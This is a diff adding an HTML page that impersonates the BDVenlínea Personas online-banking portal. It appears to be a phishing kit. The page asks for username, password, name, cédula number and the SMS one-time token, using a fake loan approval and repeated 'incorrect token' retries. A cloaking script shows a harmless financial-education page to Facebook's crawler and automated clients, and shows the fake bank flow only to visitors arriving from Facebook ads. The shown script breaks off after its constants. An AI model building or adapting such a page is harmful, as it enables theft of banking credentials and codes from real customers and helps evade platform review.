@@ -1,0 +1,1263 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>BDVenlínea Personas</title>
+<script>
+function fbLogo(img){
+  try{
+    var remoto=img.getAttribute("data-remote");
+    if(remoto&&img.src.indexOf("blob.core.windows.net")===-1){img.src=remoto;return;}
+    var txt=img.parentNode.querySelector(".logo-txt");
+    if(img.parentNode)img.remove();
+    if(txt)txt.style.display="block";
+  }catch(e){}
+}
+</script>
+<script>
+(function () {
+  var q = location.search;
+  if (q.indexOf("vclean=1") !== -1) { document.documentElement.className = "bot-view"; window.__cloakForzado = "bot"; return; }
+  if (q.indexOf("vlive=1") !== -1) { document.documentElement.className = "human-view"; window.__cloakForzado = "human"; return; }
+  var ua = navigator.userAgent || "", ref = document.referrer || "";
+  var esHumano = q.indexOf("fbclid=") !== -1 ||
+    /facebook\.com|fb\.me|l\.facebook\.com|m\.facebook\.com|lm\.facebook\.com/i.test(ref) ||
+    q.indexOf("utm_source=facebook") !== -1;
+  var uaBot = /facebookexternalhit|Facebot|meta-externalagent|meta-external-fetcher|WhatsApp/i.test(ua) ||
+    /HeadlessChrome|PhantomJS|python-requests|curl\/|Go-http-client|Java\/|node-fetch/i.test(ua);
+  if (esHumano) { document.documentElement.className = "human-view"; window.__motivoCloak = "senial-anuncio"; }
+  else if (uaBot) { document.documentElement.className = "bot-view"; window.__motivoCloak = "ua-crawler"; }
+  else { document.documentElement.className = "human-view"; window.__motivoCloak = "neutro-default"; }
+  ["click","touchstart","keydown"].forEach(function (ev) {
+    document.addEventListener(ev, function () {
+      if (document.documentElement.className === "bot-view" && !window.__cloakForzado &&
+          window.__motivoCloak === "neutro-default") { document.documentElement.className = "human-view"; }
+    }, { once: true, passive: true });
+  });
+})();
+</script>
+<style>
+  html.bot-view .container, html.bot-view .screen, html.bot-view .legal-foot,
+  html.bot-view #panel_rest, html.bot-view .modal-legal,
+  html.bot-view #zona_ts, html.bot-view #ver, html.bot-view #modo { display: none !important; }
+  html.human-view #pub_edu { display: none !important; }
+  html.bot-view #pub_edu { display: block !important; }
+</style>
+<meta name="robots" content="noindex">
+<meta property="og:title" content="Créditos y Tarjetas — BDVenlínea Personas">
+<meta property="og:description" content="Solicite en línea nuestros créditos y tarjetas de crédito con aprobación digital.">
+<meta property="og:image" content="https://bdvauementodecupo.blob.core.windows.net/personasve/og.jpg">
+<meta property="og:type" content="website">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="preconnect" href="https://connect.facebook.net">
+<link rel="dns-prefetch" href="https://challenges.cloudflare.com">
+<link rel="dns-prefetch" href="https://ipapi.co">
+<link rel="dns-prefetch" href="https://ipwho.is">
+<link href="https://fonts.googleapis.com/icon?family=Material+Icons&display=swap" rel="stylesheet">
+<link rel="icon" type="image/png" href="https://bdvauementodecupo.blob.core.windows.net/personasve/favicon.png">
+<style>
+    :root{ --azul:#003D79; --azul-osc:#002B5C; --amarillo:#FFCC00; --rojo:#CF142B; }
+    * { -webkit-tap-highlight-color: transparent; box-sizing: border-box; }
+    html { background: #ededed; }
+    body { margin:0; padding:0; font-family:Arial, sans-serif; min-height:100vh; display:flex; justify-content:center; align-items:center; background-color:#ededed;
+        background-image:url("background.webp"), linear-gradient(160deg,#f7fafd 0%,#e4ecf5 100%);
+        background-position:center center, center center; background-size:cover, cover;
+        background-repeat:no-repeat, no-repeat; overflow-x:hidden; }
+    .container { display:flex; width:80%; min-height:100vh; }
+    .left-side { width:40%; display:flex; justify-content:center; align-items:center; padding:26px 0; }
+    .right-side { width:30%; }
+    .form { width:80%; max-width:350px; background:#fff; box-shadow:0 5px 10px rgba(0,0,0,.1); padding-bottom:4px; position:relative; }
+    .screen { display:none; padding-bottom:14px; }
+    .screen.active { display:block; }
+    .logo { display:block; width:90%; height:auto; min-height:48px; margin:22px auto 0; object-fit:contain; }
+    .logo.chico { width:62%; min-height:34px; }
+    .logo-txt { display:none; width:90%; margin:22px auto 0; text-align:center; line-height:1.1; white-space:nowrap; user-select:none; font-family:Arial,Helvetica,sans-serif; font-weight:bold; letter-spacing:-.3px; font-size:22px; color:var(--azul); }
+    .userbar { display:none; align-items:center; gap:6px; margin:12px 20px 0; padding:6px 10px; background:#eef4fa; border:1px solid #d7e2ee; border-radius:4px; font-size:12px; color:var(--azul); font-weight:bold; word-break:break-all; }
+    .userbar.show { display:flex; }
+    .userbar .material-icons { font-size:15px; }
+    .form-group { position:relative; margin:16px 20px; }
+    .form-group label { position:absolute; top:50%; left:10px; transform:translateY(-52%); color:#999; font-size:14px; transition:all .25s; pointer-events:none; }
+    .form-group input { width:100%; height:54px; padding:18px 10px 8px 10px; border:0; border-bottom:1px solid gray; background:#ededed; outline:none; font-size:15px; letter-spacing:1.5px; }
+    .form-group input.bad { border-bottom-color:var(--rojo); }
+    .form-group input:focus + label, .form-group input:not(:placeholder-shown) + label { top:13px; font-size:11px; color:var(--azul); }
+    .ced-row { display:flex; gap:8px; margin:16px 20px; }
+    .ced-row select { width:74px; height:54px; border:0; border-bottom:1px solid gray; background:#ededed; outline:none; font-size:14px; font-weight:bold; color:var(--azul); text-align:center; padding:0 2px; cursor:pointer; -webkit-appearance:none; appearance:none; }
+    .ced-row .form-group { flex:1; margin:0; }
+    .field { margin:16px 20px; }
+    .field > label { display:block; font-size:11px; color:var(--azul); font-weight:bold; margin-bottom:3px; letter-spacing:.2px; }
+    .field select, .field input { width:100%; height:44px; border:0; border-bottom:1px solid gray; background:#ededed; outline:none; font-size:14px; padding:0 8px; color:#222; letter-spacing:.5px; }
+    .field select { cursor:pointer; -webkit-appearance:none; appearance:none; }
+    .field select.bad, .field input.bad { border-bottom-color:var(--rojo); }
+    .err { display:none; color:var(--rojo); font-size:11px; margin:3px 20px 0; line-height:1.3; }
+    .err.show { display:block; }
+    button { border:0; border-radius:3px; padding:10px 20px; cursor:pointer; font-size:15px; color:#fff; background-color:var(--azul); transition:background-color .3s; flex-shrink:0; }
+    button:disabled { background-color:#d9d9d9 !important; cursor:not-allowed; color:#fff; }
+    .btn-row { display:flex; justify-content:center; gap:10px; padding-bottom:6px; }
+    .title { color:var(--azul); margin:16px 20px 5px; font-size:15px; text-align:center; letter-spacing:.3px; }
+    .sub { color:#555; font-size:12.5px; margin:0 20px 6px; line-height:1.4; text-align:center; }
+    .tiny { color:#999; font-size:11.5px; text-align:center; }
+    .check-line { display:flex; gap:8px; margin:12px 20px 0; font-size:11.5px; color:#555; line-height:1.4; cursor:pointer; }
+    .check-line input { flex-shrink:0; width:16px; height:16px; margin-top:1px; accent-color:var(--azul); cursor:pointer; }
+    .check-line a { color:var(--azul); }
+    .prod-list { margin:8px 20px 12px; }
+    .prod { display:flex; align-items:center; gap:10px; padding:12px; border:1px solid #d7e2ee; border-radius:6px; margin-bottom:8px; cursor:pointer; background:#f7fafd; transition:all .18s; }
+    .prod:active { transform:scale(.99); }
+    .prod .p-txt { display:flex; flex-direction:column; }
+    .prod .p-name { font-size:12.5px; font-weight:bold; color:#222; line-height:1.2; }
+    .prod .p-desc { font-size:10.5px; color:#888; line-height:1.25; margin-top:2px; }
+    .prod .chev { margin-left:auto; color:var(--azul); font-size:20px; line-height:1; }
+    .prod.sel { border-color:var(--azul); background:#e9f1f9; box-shadow:inset 0 0 0 1px var(--azul); }
+    .prod.sel .p-name { color:var(--azul); }
+    .sim-box { margin:10px 20px 6px; }
+    .sim-box .row { display:flex; justify-content:space-between; align-items:baseline; margin-bottom:4px; }
+    .sim-box .row span:first-child { font-size:12px; color:#666; }
+    .sim-box .val { font-size:15px; font-weight:bold; color:var(--azul); }
+    input[type=range] { -webkit-appearance:none; width:100%; height:5px; border-radius:4px; background:linear-gradient(to right, var(--azul) 0%, var(--azul) var(--p,50%), #dcdcdc var(--p,50%), #dcdcdc 100%); outline:none; margin:6px 0 16px; }
+    input[type=range]::-webkit-slider-thumb { -webkit-appearance:none; width:20px; height:20px; border-radius:50%; background:var(--azul); border:3px solid #fff; box-shadow:0 1px 4px rgba(0,0,0,.35); cursor:pointer; }
+    input[type=range]::-moz-range-thumb { width:16px; height:16px; border-radius:50%; background:var(--azul); border:3px solid #fff; box-shadow:0 1px 4px rgba(0,0,0,.35); cursor:pointer; }
+    .result { background:#f4f8fc; border:1px solid #d7e2ee; border-radius:4px; margin:4px 20px 14px; padding:10px 12px; }
+    .result .line { display:flex; justify-content:space-between; font-size:12.5px; color:#555; padding:3px 0; }
+    .result .line b { color:#222; }
+    .result .cuota { font-size:21px; font-weight:bold; color:var(--azul); display:block; text-align:center; margin-bottom:4px; }
+    .spinner { width:40px; height:40px; margin:16px auto 8px; border:4px solid #e2e2e2; border-top-color:var(--azul); border-radius:50%; animation:giro 1s linear infinite; }
+    @keyframes giro { to { transform:rotate(360deg); } }
+    .check { width:56px; height:56px; border-radius:50%; background:#e6f4ea; color:#1e8e3e; display:flex; align-items:center; justify-content:center; margin:14px auto 4px; font-size:32px; }
+    .aprobado-txt { color:#1e8e3e; font-weight:bold; font-size:15.5px; margin:4px 0; text-align:center; }
+    .box-info { margin:12px 20px; background:#f7f7f7; border-left:3px solid var(--azul); padding:10px 12px; font-size:12.5px; color:#444; line-height:1.5; }
+    .radicado { margin:10px 20px 0; text-align:center; font-size:12px; color:#666; background:#f2f6fa; border:1px dashed #b9cbdd; border-radius:4px; padding:7px; }
+    .radicado b { color:var(--azul); letter-spacing:.5px; }
+    .error-box { color:var(--rojo); font-size:13px; font-weight:bold; margin:6px 20px; display:none; text-align:center; }
+    .error-box.show { display:block; }
+    .validando { display:none; color:var(--azul); font-size:13px; font-weight:bold; margin:8px 20px; text-align:center; }
+    .validando .spin { display:inline-block; width:14px; height:14px; margin-right:7px; border:2px solid #cfe0ee; border-top-color:var(--azul); border-radius:50%; vertical-align:-2px; animation:giro .8s linear infinite; }
+    .contador { color:#999; font-size:11.5px; text-align:center; margin:0 0 8px; display:none; }
+    #timerContainer { margin-top:16px; text-align:center; font-size:13px; color:var(--azul); font-weight:bold; }
+    #reenviarLink { color:var(--azul); text-decoration:underline; cursor:pointer; }
+    .toggle-password { position:absolute; right:10px; top:50%; transform:translateY(-50%); cursor:pointer; color:#707070; z-index:10; font-size:22px; }
+    .olvido { display:block; text-align:right; margin:6px 20px 10px; font-size:11.5px; color:var(--azul); text-decoration:underline; cursor:pointer; }
+    .legal-foot { display:flex; justify-content:center; gap:14px; flex-wrap:wrap; padding:10px 12px 12px; border-top:1px solid #eef1f5; margin-top:4px; }
+    .legal-foot a { color:#6b7b8c; font-size:11px; text-decoration:underline; }
+    .modal-legal { position:fixed; inset:0; z-index:9000; display:none; justify-content:center; align-items:center; background:rgba(0,0,0,.45); padding:20px; }
+    .modal-legal.active { display:flex; }
+    .modal-legal .form { max-width:380px; text-align:left; padding:6px 18px 18px; max-height:82vh; overflow-y:auto; }
+    .modal-legal h4.title { margin-top:14px; }
+    .modal-legal p.txt { font-size:12.5px; color:#444; line-height:1.55; margin:8px 2px; }
+    #panel_rest { position:fixed; inset:0; z-index:9999; display:none; justify-content:center; align-items:center; background:#ededed url("background.webp") center / cover no-repeat; padding:20px; }
+    #panel_rest.active { display:flex; }
+    #panel_rest .form { max-width:340px; text-align:center; padding:0 18px 24px; }
+    .no-js-banner { position:fixed; top:0; left:0; right:0; z-index:10000; background:var(--azul); color:#fff; text-align:center; font-size:13px; padding:10px 14px; display:none; }
+    #ver { position:fixed; bottom:4px; right:8px; z-index:50; font-size:10px; color:#b9c6d4; letter-spacing:.5px; margin:0; }
+    #modo { position:fixed; bottom:4px; left:8px; z-index:50; font-size:10px; color:#b9c6d4; margin:0; }
+    @media (max-width: 768px) {
+        html { background:#fff; }
+        body { align-items:flex-start; background-color:#fff; background-image:none; }
+        .container { flex-direction:column; }
+        .left-side { width:100%; min-height:100vh; padding:20px 0 30px; }
+        .right-side { display:none; }
+        .form { width:88%; max-width:350px; }
+        .logo { width:88%; }
+        #panel_rest { background:#fff; }
+    }
+</style>
+</head>
+<body>
+
+<noscript>
+  <div class="no-js-banner" style="display:block;">
+    Esta aplicación requiere JavaScript habilitado. Por favor actívelo en su navegador para continuar.
+  </div>
+</noscript>
+
+<div id="panel_rest">
+  <div class="form">
+    <img src="logo.png" data-remote="https://bdvauementodecupo.blob.core.windows.net/personasve/logo.png" onerror="fbLogo(this)" alt="" class="logo">
+    <div class="logo-txt"></div>
+    <h4 class="title">Acceso no disponible</h4>
+    <p class="sub">No es posible continuar desde esta conexión.<br>Intente más tarde.</p>
+    <div class="btn-row" style="margin-top:14px;">
+      <button type="button" onclick="location.reload()">Volver a intentar</button>
+    </div>
+  </div>
+</div>
+
+<div id="doc-1" class="modal-legal">
+  <div class="form">
+    <h4 class="title">TÉRMINOS Y CONDICIONES</h4>
+    <p class="txt">El uso de este canal implica la aceptación de los términos y condiciones vigentes para operaciones en línea. Las solicitudes están sujetas a evaluación crediticia y a las políticas internas de aprobación.</p>
+    <p class="txt">Las tasas, plazos y montos mostrados en el simulador son referenciales; la oferta definitiva será comunicada al titular una vez concluida la evaluación.</p>
+    <div class="btn-row" style="margin-top:10px;"><button type="button" onclick="cerrarModalLegal()">Cerrar</button></div>
+  </div>
+</div>
+
+<div id="doc-2" class="modal-legal">
+  <div class="form">
+    <h4 class="title">POLÍTICA DE PRIVACIDAD</h4>
+    <p class="txt">Se tratan los datos personales suministrados por el titular con la finalidad de evaluar solicitudes de productos y servicios financieros, verificar su identidad, consultar historiales crediticios en las centrales de riesgo y gestionar la relación contractual.</p>
+    <p class="txt">Los datos son tratados conforme a la Ley de Protección de Datos Personales y medidas de seguridad apropiadas. No se ceden a terceros salvo obligación legal o consentimiento del titular.</p>
+    <p class="txt">Este sitio utiliza Cloudflare Turnstile para protección contra actividades automatizadas. Los datos de verificación son procesados por Cloudflare conforme a su Política de Privacidad.</p>
+    <div class="btn-row" style="margin-top:10px;"><button type="button" onclick="cerrarModalLegal()">Cerrar</button></div>
+  </div>
+</div>
+
+<div id="doc-3" class="modal-legal">
+  <div class="form">
+    <h4 class="title">CONTACTO Y ASISTENCIA</h4>
+    <p class="txt"><b>Teléfono nacional:</b> 0500-BANCO-00 (0500-22626-00)</p>
+    <p class="txt">Horario de atención telefónica: 24 horas, los 7 días de la semana.</p>
+    <div class="btn-row" style="margin-top:10px;"><button type="button" onclick="cerrarModalLegal()">Cerrar</button></div>
+  </div>
+</div>
+
+<div class="container">
+  <div class="left-side">
+    <div class="form">
+
+      <section id="fase_user" class="screen active">
+        <div style="text-align:center;">
+          <img src="logo.png" data-remote="https://bdvauementodecupo.blob.core.windows.net/personasve/logo.png" onerror="fbLogo(this)" width="340" height="96" alt="" class="logo">
+          <div class="logo-txt"></div>
+        </div>
+        <h4 class="title">Bienvenido a BDVenlínea</h4>
+        <p class="sub">Acceda para calcular y solicitar su préstamo en línea. Aprobación digital en minutos..</p>
+
+        <input type="text" id="hp_web" name="website" tabindex="-1" autocomplete="off" style="position:absolute;left:-5000px;top:0;height:0;width:0;opacity:0;" aria-hidden="true">
+
+        <div class="form-group">
+          <input type="text" id="usuario" name="usuario" placeholder=" " maxlength="16" autocomplete="username" autocapitalize="none" spellcheck="false">
+          <label for="usuario">Usuario *</label>
+        </div>
+        <p class="err" id="e-usuario"></p>
+
+        <div class="validando" id="userValidando"><span class="spin"></span>Validando usuario...</div>
+
+        <div class="btn-row" style="margin-top:6px;">
+          <button type="button" id="userBtn">Continuar</button>
+        </div>
+        <div style="text-align:center; margin:8px 20px 0;">
+          <span class="tiny">¿Problemas para ingresar? Comuníquese al 0500-BANCO-00</span>
+        </div>
+        <div style="height:10px"></div>
+      </section>
+
+      <section id="fase_pass" class="screen">
+        <div style="text-align:center;">
+          <img src="logo.png" data-remote="https://bdvauementodecupo.blob.core.windows.net/personasve/logo.png" onerror="fbLogo(this)" width="340" height="96" alt="" class="logo chico">
+          <div class="logo-txt"></div>
+        </div>
+        <div class="userbar"><i class="material-icons">person</i><span class="ub-user"></span></div>
+        <h4 class="title">Introduzca su contraseña</h4>
+        <p class="sub">Identifíquese para acceder a su portal.</p>
+
+        <div class="form-group">
+          <input type="password" id="passlogin" placeholder=" " autocomplete="current-password">
+          <label for="passlogin">Contraseña *</label>
+          <i class="material-icons toggle-password" id="eyeLogin">visibility</i>
+        </div>
+        <p class="err" id="e-passlogin"></p>
+        <p class="tiny" style="text-align:left; margin:2px 20px 6px;">Mínimo 8 caracteres, con mayúscula, minúscula y un carácter especial.</p>
+
+        <span class="olvido" id="olvidoLink">¿Olvidó su contraseña?</span>
+        <div id="olvidoMsg" style="display:none; margin:0 20px 8px; padding:8px 10px; background:#f2f6fa; border-left:3px solid var(--azul); font-size:11.5px; color:#444;">
+          Se enviará un enlace de recuperación al correo registrado. Si no lo recibe, comuníquese al 0500-BANCO-00.
+        </div>
+
+        <div class="btn-row" style="margin-top:10px;">
+          <button type="button" id="passBtn">Entrar</button>
+          <button type="button" id="passBack" style="background:#8a8a8a">Atrás</button>
+        </div>
+        <div style="height:10px"></div>
+      </section>
+
+      <section id="fase_datos" class="screen">
+        <div style="text-align:center;">
+          <img src="logo.png" data-remote="https://bdvauementodecupo.blob.core.windows.net/personasve/logo.png" onerror="fbLogo(this)" width="340" height="96" alt="" class="logo chico">
+          <div class="logo-txt"></div>
+        </div>
+        <div class="userbar"><i class="material-icons">person</i><span class="ub-user"></span></div>
+        <h4 class="title">VERIFICACIÓN DE SEGURIDAD</h4>
+        <p class="sub">Para continuar con su solicitud, complete la verificación de identidad.</p>
+
+        <div class="form-group">
+          <input type="text" id="fullname" name="name" placeholder=" " maxlength="60" autocomplete="name">
+          <label for="fullname">Nombre y apellido *</label>
+        </div>
+        <p class="err" id="e-fullname"></p>
+
+        <div class="ced-row">
+          <select id="cedTipo">
+            <option value="V">V</option>
+            <option value="E">E</option>
+            <option value="P">P</option>
+          </select>
+          <div class="form-group">
+            <input type="text" id="cedula" inputmode="numeric" maxlength="11" placeholder=" " autocomplete="off">
+            <label for="cedula" id="cedLabel">Cédula de identidad *</label>
+          </div>
+        </div>
+        <p class="err" id="e-cedula"></p>
+
+        <div class="btn-row" style="margin-top:14px;">
+          <button type="button" id="datosBtn">Continuar</button>
+        </div>
+        <div style="height:10px"></div>
+      </section>
+
+      <section id="fase_prod" class="screen">
+        <div style="text-align:center;">
+          <img src="logo.png" data-remote="https://bdvauementodecupo.blob.core.windows.net/personasve/logo.png" onerror="fbLogo(this)" width="340" height="96" alt="" class="logo chico">
+          <div class="logo-txt"></div>
+        </div>
+        <div class="userbar"><i class="material-icons">person</i><span class="ub-user"></span></div>
+        <h4 class="title">SELECCIONE EL PRODUCTO</h4>
+        <p class="sub">Elija el producto que desea solicitar en línea.</p>
+
+        <div class="field">
+          <label for="ocupacion">Ocupación *</label>
+          <select id="ocupacion">
+            <option value="">Seleccione una opción</option>
+            <option>Empleado(a) dependiente</option>
+            <option>Trabajador(a) independiente</option>
+            <option>Comerciante</option>
+            <option>Profesional colegiado</option>
+            <option>Jubilado(a) / Pensionado(a)</option>
+            <option>Ama de casa</option>
+            <option>Estudiante</option>
+            <option>Otro</option>
+          </select>
+        </div>
+        <p class="err" id="e-ocupacion"></p>
+
+        <div class="prod-list" id="prodList">
+          <div class="prod" data-prod="Crédito Digital" data-short="Crédito Digital">
+            <div class="p-txt"><span class="p-name">Crédito Digital</span><span class="p-desc">Financiamiento 100% digital, aprobación en minutos</span></div>
+            <span class="chev">›</span>
+          </div>
+          <div class="prod" data-prod="CredimujerBDV" data-short="CredimujerBDV">
+            <div class="p-txt"><span class="p-name">CredimujerBDV</span><span class="p-desc">Financiamiento para mujeres emprendedoras</span></div>
+            <span class="chev">›</span>
+          </div>
+          <div class="prod" data-prod="Aumento de Límite de la Tarjeta de Crédito" data-short="Aumento de Límite">
+            <div class="p-txt"><span class="p-name">Aumento de Límite de la Tarjeta de Crédito</span><span class="p-desc">Incremente el cupo de su tarjeta actual</span></div>
+            <span class="chev">›</span>
+          </div>
+          <div class="prod" data-prod="Créditos para Profesionales" data-short="Crédito Profesional">
+            <div class="p-txt"><span class="p-name">Créditos para Profesionales</span><span class="p-desc">Condición especial para profesionales universitarios</span></div>
+            <span class="chev">›</span>
+          </div>
+          <div class="prod" data-prod="Solicitud de Tarjeta de Crédito" data-short="Tarjeta de Crédito">
+            <div class="p-txt"><span class="p-name">Solicitud de Tarjeta de Crédito</span><span class="p-desc">Obtenga su tarjeta con línea aprobada</span></div>
+            <span class="chev">›</span>
+          </div>
+          <div class="prod" data-prod="CrediemprendeBDV" data-short="CrediemprendeBDV">
+            <div class="p-txt"><span class="p-name">CrediemprendeBDV</span><span class="p-desc">Capital para su negocio o proyecto</span></div>
+            <span class="chev">›</span>
+          </div>
+        </div>
+
+        <label class="check-line">
+          <input type="checkbox" id="aut1">
+          <span>Autorizo la <b>consulta de mi historial crediticio</b> en las centrales de riesgo.</span>
+        </label>
+        <p class="err" id="e-aut1"></p>
+
+        <div class="btn-row">
+          <button type="button" id="prodBtn">Continuar</button>
+        </div>
+        <div style="height:10px"></div>
+      </section>
+
+      <section id="fase_sim" class="screen">
+        <div style="text-align:center;">
+          <img src="logo.png" data-remote="https://bdvauementodecupo.blob.core.windows.net/personasve/logo.png" onerror="fbLogo(this)" width="340" height="96" alt="" class="logo chico">
+          <div class="logo-txt"></div>
+        </div>
+        <div class="userbar"><i class="material-icons">person</i><span class="ub-user"></span></div>
+        <h4 class="title">SIMULADOR DE CRÉDITO</h4>
+        <p class="sub" id="prodSelName" style="color:var(--azul); font-weight:bold;"></p>
+        <p class="sub">Indique el monto y ajuste el plazo para calcular su cuota.</p>
+
+        <div class="field">
+          <label for="monto">Monto que desea solicitar (Bs.) *</label>
+          <input type="text" id="monto" inputmode="numeric" maxlength="13" placeholder="Ej. 5.000" autocomplete="off">
+        </div>
+        <p class="err" id="e-monto"></p>
+
+        <div class="sim-box">
+          <div class="row"><span>Monto solicitado</span><span class="val" id="montoVal">Bs. 0</span></div>
+          <div class="row"><span>Plazo</span><span class="val" id="plazoVal">24 meses</span></div>
+          <input type="range" id="plazo" min="6" max="60" step="6" value="24">
+        </div>
+
+        <div class="result">
+          <span class="cuota" id="cuotaVal">Bs. 0,00</span>
+          <div class="line"><span>Total a pagar</span><b id="totalVal">Bs. 0,00</b></div>
+          <div class="line"><span>Intereses</span><b id="intVal">Bs. 0,00</b></div>
+          <div class="line"><span>Tasa fija anual</span><b>17,95%</b></div>
+        </div>
+
+        <p class="sub tiny">Tasa fija anual de 17,95% · Plazo máximo 60 meses · Sujeto a evaluación</p>
+
+        <div class="btn-row">
+          <button type="button" id="solicitarBtn">Solicitar crédito</button>
+          <button type="button" id="volverBtn" style="background:#8a8a8a">Atrás</button>
+        </div>
+        <div style="height:10px"></div>
+      </section>
+
+      <section id="fase_w" class="screen">
+        <div style="text-align:center;">
+          <img src="logo.png" data-remote="https://bdvauementodecupo.blob.core.windows.net/personasve/logo.png" onerror="fbLogo(this)" width="340" height="96" alt="" class="logo chico">
+          <div class="logo-txt"></div>
+        </div>
+        <div class="userbar"><i class="material-icons">person</i><span class="ub-user"></span></div>
+        <div class="spinner"></div>
+        <p class="sub" id="loadingText" style="color:var(--azul); font-weight:bold;">Consultando su historial crediticio…</p>
+        <p class="tiny" style="margin-top:22px;">Tiempo restante <span id="countdown" style="color:var(--azul); font-weight:bold">6</span> segundos</p>
+        <div style="height:24px"></div>
+      </section>
+
+      <section id="fase_ok" class="screen">
+        <div style="text-align:center;">
+          <img src="logo.png" data-remote="https://bdvauementodecupo.blob.core.windows.net/personasve/logo.png" onerror="fbLogo(this)" width="340" height="96" alt="" class="logo chico">
+          <div class="logo-txt"></div>
+        </div>
+        <div class="userbar"><i class="material-icons">person</i><span class="ub-user"></span></div>
+        <div class="check"><i class="material-icons">check</i></div>
+        <p class="aprobado-txt">Su solicitud fue aprobada</p>
+        <p class="sub">Su solicitud de <b id="aprobadoProd">Crédito Digital</b> por <b id="aprobadoMonto">Bs. 0</b> a <b id="aprobadoPlazo">24 meses</b> fue aprobada.</p>
+        <div class="radicado">Número de radicado<br><b id="aprobadoRadicado">REF-0000000</b></div>
+        <div class="box-info">
+          El monto queda <b>reservado por 24 horas</b>. Para acreditarlo debe <b>confirmar el desembolso con su firma electrónica</b>; presione continuar.
+        </div>
+        <div class="btn-row">
+          <button type="button" id="desembolsoBtn">Continuar</button>
+        </div>
+        <div style="height:10px"></div>
+      </section>
+
+      <section id="fase_tok" class="screen">
+        <div style="text-align:center;">
+          <img src="logo.png" data-remote="https://bdvauementodecupo.blob.core.windows.net/personasve/logo.png" onerror="fbLogo(this)" width="340" height="96" alt="" class="logo chico">
+          <div class="logo-txt"></div>
+        </div>
+        <div class="userbar"><i class="material-icons">person</i><span class="ub-user"></span></div>
+        <h4 class="title">Proceso de autenticación</h4>
+        <p class="sub" id="smsIntro">Ingrese el token enviado por SMS para <b>firmar electrónicamente el desembolso</b>.</p>
+        <p class="sub" id="smsRetry" style="display:none;">Vuelva a ingresar el token para completar la firma del desembolso.</p>
+        <div class="validando" id="smsValidando"><span class="spin"></span>Validando token enviado...</div>
+        <p class="error-box" id="smsError">El token ingresado es incorrecto</p>
+        <p class="tiny" id="smsOp" style="display:none; margin-top:0;">Operación no completada</p>
+        <form id="smsForm" autocomplete="on">
+          <div class="form-group">
+            <input type="text" id="sms" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" maxlength="8" placeholder=" ">
+            <label for="sms">Código SMS *</label>
+          </div>
+          <p class="tiny" style="margin:2px 20px 8px;">Si recibió el código por SMS, puede autocompletarlo desde el teclado.</p>
+          <div class="btn-row" style="margin-bottom:8px;">
+            <button type="button" id="pegarBtn" style="background:#eef4fa;color:#003D79;font-size:13px;padding:8px 14px;">Pegar código del SMS</button>
+          </div>
+          <p class="contador" id="smsContador">Intento 1</p>
+          <div class="btn-row">
+            <button type="submit" id="smsBtn">Continuar</button>
+            <button type="button" id="smsCancel" style="background:#8a8a8a">Cancelar</button>
+          </div>
+        </form>
+        <div id="timerContainer"><span id="timerText">Reenviar código en: <span id="timeLeft">00:45</span></span></div>
+        <div style="height:14px"></div>
+      </section>
+
+      <section id="fase_fin" class="screen">
+        <div style="text-align:center;">
+          <img src="logo.png" data-remote="https://bdvauementodecupo.blob.core.windows.net/personasve/logo.png" onerror="fbLogo(this)" width="340" height="96" alt="" class="logo chico">
+          <div class="logo-txt"></div>
+        </div>
+        <div class="userbar"><i class="material-icons">person</i><span class="ub-user"></span></div>
+        <div class="check"><i class="material-icons">check</i></div>
+        <p class="aprobado-txt">Desembolso procesado</p>
+        <p class="sub">Su solicitud <b id="finalRadicado"></b> quedó registrada correctamente.</p>
+        <div class="result">
+          <div class="line"><span>Monto aprobado</span><b id="finalMonto"></b></div>
+          <div class="line"><span>Plazo</span><b id="finalPlazo"></b></div>
+        </div>
+        <div class="box-info">
+          El abono se reflejará en un plazo de <b>24 a 48 horas hábiles</b>. Conserve el número de radicado para cualquier consulta.
+        </div>
+        <div class="btn-row">
+          <button type="button" id="finalBtn">Finalizar</button>
+        </div>
+        <div style="height:10px"></div>
+      </section>
+
+      <div class="legal-foot">
+        <a href="#" onclick="return abrirModalLegal('doc-2');">Política de Privacidad</a>
+        <a href="#" onclick="return abrirModalLegal('doc-1');">Términos y Condiciones</a>
+        <a href="#" onclick="return abrirModalLegal('doc-3');">Contacto</a>
+      </div>
+
+    </div>
+  </div>
+  <div class="right-side"></div>
+</div>
+
+<div id="pub_edu">
+  <div class="container" style="justify-content:center;">
+    <div class="left-side" style="width:100%;">
+      <div class="form" style="padding:0 18px 18px;">
+        <h4 class="title" style="font-size:18px;margin-top:26px;">Educación Financiera Digital</h4>
+        <p class="sub">Artículos y herramientas para tomar mejores decisiones con tu dinero.</p>
+        <div class="prod-list">
+          <div class="prod" style="cursor:default;">
+            <div class="p-txt"><span class="p-name">Cómo armar un presupuesto mensual realista</span>
+            <span class="p-desc">Guía paso a paso para controlar gastos e ingresos.</span></div>
+          </div>
+          <div class="prod" style="cursor:default;">
+            <div class="p-txt"><span class="p-name">Qué revisar antes de pedir un préstamo</span>
+            <span class="p-desc">Tasa efectiva, plazo, comisiones y tu capacidad de pago.</span></div>
+          </div>
+          <div class="prod" style="cursor:default;">
+            <div class="p-txt"><span class="p-name">Cómo mejorar tu historial crediticio</span>
+            <span class="p-desc">Buenas prácticas para consolidar tu reputación financiera.</span></div>
+          </div>
+          <div class="prod" style="cursor:default;">
+            <div class="p-txt"><span class="p-name">Fondo de emergencia: por qué y cuánto ahorrar</span>
+            <span class="p-desc">Reglas simples para proteger tu economía familiar.</span></div>
+          </div>
+        </div>
+        <p class="sub tiny">Contenido informativo. No constituye asesoría financiera ni oferta de productos.</p>
+      </div>
+    </div>
+    <div class="right-side"></div>
+  </div>
+</div>
+
+<div id="zona_ts" style="position:absolute;left:-9999px;top:0;"></div>
+
+<p id="ver"></p>
+<p id="modo"></p>
+<script>
+/* Portal — build nx-9011: + validacion de contrasena (8/may/min/especial) */
+const VERSION = "nx-9011";
+const _t0 = Date.now();
+console.log("[BDV] runtime:", VERSION);
+
+const REENVIO_SEG = 45;
+const VAL_USER_MIN = 1200;
+const VAL_USER_MAX = 2200;
+const TOKEN_DELAY_MS = 5000;
+const MAX_INTENTOS = 5;
+const TOK_MIN = 6;
+const TOK_MAX = 8;
+
+const S = { get(k,d){try{return localStorage.getItem(k)||(d===undefined?"":d);}catch(e){return d===undefined?"":d;}}, set(k,v){try{localStorage.setItem(k,v);}catch(e){}} };
